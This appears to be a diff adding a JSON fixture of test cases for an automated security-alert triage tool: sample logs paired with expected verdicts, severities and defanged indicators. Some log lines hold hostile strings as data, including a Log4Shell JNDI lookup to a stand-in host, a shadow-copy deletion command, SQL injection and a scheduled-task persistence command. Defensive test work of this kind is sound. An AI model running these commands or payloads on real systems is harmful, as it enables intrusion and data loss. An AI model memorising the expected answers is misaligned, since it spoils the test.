@@ -1,0 +1,567 @@
+{
+  "version": 1,
+  "cases": [
+    {
+      "id": "vpn-brute-force-success-confirmed",
+      "log": [
+        "timezone UTC+7",
+        "Alert: VPN brute force",
+        "2026-12-23 02:10:04 VPN-GW01 login failed user=user01 src=203.0.113.45",
+        "2026-12-23 02:11:04 VPN-GW01 login failed user=user01 src=203.0.113.45",
+        "2026-12-23 02:12:04 VPN-GW01 login failed user=user01 src=203.0.113.45",
+        "2026-12-23 02:13:04 VPN-GW01 login failed user=user01 src=203.0.113.45",
+        "2026-12-23 02:15:10 VPN-GW01 login success user=user01 src=203.0.113.45 assigned=10.10.5.20 mfa=none",
+        "2026-12-23 02:18:33 FW01 allow src=10.10.5.20 dst=10.10.8.8 port=445",
+        "Action: 02:25 disabled user01, blocked 203.0.113.45",
+        "The account owner confirmed they did not log in."
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "account-compromise",
+          "brute-force"
+        ],
+        "confidence": "High",
+        "contains": [
+          "203[.]0[.]113[.]45",
+          "T1110",
+          "T1078"
+        ]
+      }
+    },
+    {
+      "id": "ssh-brute-force-failed",
+      "log": [
+        "Dec 23 03:00:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2",
+        "Dec 23 03:01:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2",
+        "Dec 23 03:02:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2",
+        "Dec 23 03:03:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2",
+        "Dec 23 03:04:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2",
+        "Dec 23 03:05:11 web01 sshd[99]: Failed password for invalid user test from 198.51.100.7 port 4022 ssh2"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "brute-force"
+        ]
+      }
+    },
+    {
+      "id": "spray-no-success",
+      "log": [
+        "2026-12-23T04:00:00Z AAD sign-in failure user=staff0 ip=198.51.100.9",
+        "2026-12-23T04:01:00Z AAD sign-in failure user=staff1 ip=198.51.100.9",
+        "2026-12-23T04:02:00Z AAD sign-in failure user=staff2 ip=198.51.100.9",
+        "2026-12-23T04:03:00Z AAD sign-in failure user=staff3 ip=198.51.100.9",
+        "2026-12-23T04:04:00Z AAD sign-in failure user=staff4 ip=198.51.100.9",
+        "2026-12-23T04:05:00Z AAD sign-in failure user=staff5 ip=198.51.100.9"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "spray-then-success",
+      "log": [
+        "2026-12-23T04:00:00Z AAD sign-in failure user=staff0 ip=198.51.100.9",
+        "2026-12-23T04:01:00Z AAD sign-in failure user=staff1 ip=198.51.100.9",
+        "2026-12-23T04:02:00Z AAD sign-in failure user=staff2 ip=198.51.100.9",
+        "2026-12-23T04:03:00Z AAD sign-in failure user=staff3 ip=198.51.100.9",
+        "2026-12-23T04:04:00Z AAD sign-in failure user=staff4 ip=198.51.100.9",
+        "2026-12-23T04:05:00Z AAD sign-in failure user=staff5 ip=198.51.100.9",
+        "2026-12-23T04:09:00Z AAD sign-in success user=staff3 ip=198.51.100.9"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "account-compromise",
+          "password-spray"
+        ]
+      }
+    },
+    {
+      "id": "forgotten-password",
+      "log": [
+        "2026-12-23 02:10:04 VPN-GW01 login failed user=user01 src=192.0.2.4",
+        "2026-12-23 02:10:30 VPN-GW01 login success user=user01 src=192.0.2.4"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "authorised-scan",
+      "log": [
+        "Alert: Port scan detected src=10.20.0.5",
+        "This is the authorized vulnerability scanner, change request approved."
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "severity": "Low",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "unauthorised-is-not-authorised",
+      "log": [
+        "Alert: Port scan detected src=198.51.100.20 unauthorized source"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "thai-authorised-pentest",
+      "log": [
+        "แจ้งเตือน SQL injection จาก 198.51.100.8",
+        "ทีมงานยืนยันว่าเป็นการทดสอบเจาะระบบที่ได้รับอนุญาต"
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "severity": "Low",
+        "scenarios": [
+          "sql-injection"
+        ]
+      }
+    },
+    {
+      "id": "thai-not-authorised",
+      "log": [
+        "สแกนพอร์ตจาก 198.51.100.8 ไม่ได้รับอนุญาต"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "port-scan"
+        ]
+      }
+    },
+    {
+      "id": "sqli-blocked",
+      "log": [
+        "2026-12-23 02:10:04 WAF01 blocked GET /item?id=1 union select src=198.51.100.8 status=403",
+        "2026-12-23 02:10:05 WAF01 blocked GET /item?id=2 union select src=198.51.100.8 status=403"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "sql-injection"
+        ],
+        "confidence": "High"
+      }
+    },
+    {
+      "id": "sqli-unknown-outcome",
+      "log": [
+        "2026-12-23 02:10:04 WEB01 GET /item?id=1 union select src=198.51.100.8 status=200"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "sql-injection"
+        ]
+      }
+    },
+    {
+      "id": "log4shell",
+      "log": [
+        "2026-12-23 02:10:04 WEB01 GET /?x=${jndi:ldap://bad.example.com/a} src=198.51.100.8"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "web-exploit"
+        ],
+        "contains": [
+          "bad[.]example[.]com"
+        ]
+      }
+    },
+    {
+      "id": "malware-quarantined",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 EDR malware detected file=invoice.exe action=quarantined sha256=aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "malware"
+        ],
+        "contains": [
+          "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa"
+        ],
+        "absent": [
+          "invoice[.]exe"
+        ]
+      }
+    },
+    {
+      "id": "malware-ran",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 EDR trojan detected file=x.exe action=allowed"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "ransomware",
+      "log": [
+        "Alert: ransomware behaviour on FILE01, files encrypted"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "ransomware-prevented",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 EDR ransomware prevented file=x.exe"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "shadow-copies",
+      "log": [
+        "2026-12-23 02:10:04 SRV02 process=vssadmin.exe cmd=\"vssadmin delete shadows /all\""
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "inhibit-recovery"
+        ]
+      }
+    },
+    {
+      "id": "web-shell",
+      "log": [
+        "2026-12-23 02:10:04 WEB01 parent=w3wp.exe process=cmd.exe"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "web-shell"
+        ]
+      }
+    },
+    {
+      "id": "encoded-powershell",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 process=powershell.exe args=-enc SQBFAFgA"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "powershell"
+        ]
+      }
+    },
+    {
+      "id": "normal-powershell",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 process=powershell.exe args=Get-Date"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "mimikatz",
+      "log": [
+        "2026-12-23 02:10:04 SRV02 process=mimikatz.exe user=svc1"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "credential-dump"
+        ]
+      }
+    },
+    {
+      "id": "psexec",
+      "log": [
+        "2026-12-23 02:10:04 SRV02 service PSEXESVC installed user=ops2"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "lateral-movement"
+        ]
+      }
+    },
+    {
+      "id": "c2-confirmed",
+      "log": [
+        "2026-12-23 02:10:04 FW01 allow beacon src=10.1.1.5 dst=198.51.100.60",
+        "Confirmed malicious by IR team"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "c2"
+        ],
+        "confidence": "High",
+        "contains": [
+          "198[.]51[.]100[.]60"
+        ]
+      }
+    },
+    {
+      "id": "c2-blocked",
+      "log": [
+        "2026-12-23 02:10:04 FW01 denied c2 callback src=10.1.1.5 dst=198.51.100.60"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Medium",
+        "scenarios": [
+          "c2"
+        ]
+      }
+    },
+    {
+      "id": "exfil",
+      "log": [
+        "2026-12-23 02:10:04 PROXY01 large upload user=user09 dst=203.0.113.90 bytes=9000000000"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exfiltration"
+        ]
+      }
+    },
+    {
+      "id": "phishing-delivered",
+      "log": [
+        "User reported phishing email with link https://login.example.net/x"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "phishing"
+        ],
+        "contains": [
+          "hxxps://login[.]example[.]net/x"
+        ]
+      }
+    },
+    {
+      "id": "phishing-blocked",
+      "log": [
+        "2026-12-23 02:10:04 MAIL01 phishing email blocked sender=a@bad.example.org"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "log-cleared",
+      "log": [
+        "2026-12-23 02:10:04 DC01 EventID=1102 audit log was cleared user=ops2"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "log-cleared"
+        ],
+        "contains": [
+          "T1685.005"
+        ]
+      }
+    },
+    {
+      "id": "defender-off",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 Defender real-time protection disabled user=user01"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "defense-disabled"
+        ]
+      }
+    },
+    {
+      "id": "new-admin",
+      "log": [
+        "2026-12-23 02:10:04 DC01 EventID=4728 user=user55 added to Domain Admins by ops2"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "mfa-fatigue",
+      "log": [
+        "Alert: MFA fatigue, 40 requests for user01 in 5 minutes"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "mfa-fatigue"
+        ]
+      }
+    },
+    {
+      "id": "travel",
+      "log": [
+        "Alert: Impossible travel user=user01 Bangkok then Paris"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "impossible-travel"
+        ]
+      }
+    },
+    {
+      "id": "false-positive",
+      "log": [
+        "Alert: malware detected on PC-07",
+        "Vendor confirmed this is a false positive signature"
+      ],
+      "expect": {
+        "verdict": "FP",
+        "severity": "Low",
+        "scenarios": [
+          "malware"
+        ]
+      }
+    },
+    {
+      "id": "not-false-positive",
+      "log": [
+        "Alert: ransomware on PC-07",
+        "This is not a false positive"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware"
+        ]
+      }
+    },
+    {
+      "id": "ddos",
+      "log": [
+        "Alert: SYN flood against WEB01"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ddos"
+        ]
+      }
+    },
+    {
+      "id": "dns-tunnel",
+      "log": [
+        "2026-12-23 02:10:04 DNS01 dns tunneling suspected host=PC-07 domain=x.bad.example.com"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dns-tunnel"
+        ]
+      }
+    },
+    {
+      "id": "schtasks",
+      "log": [
+        "2026-12-23 02:10:04 PC-07 cmd=\"schtasks /create /tn upd /tr c:\\t\\u.exe\""
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence"
+        ]
+      }
+    },
+    {
+      "id": "nothing-known",
+      "log": [
+        "printer PRN01 is out of paper"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "action-does-not-mean-blocked",
+      "log": [
+        "2026-12-23 02:10:04 FW01 allow beacon src=10.1.1.5 dst=198.51.100.60",
+        "Action: blocked 198.51.100.60"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "c2"
+        ]
+      }
+    }
+  ]
+}
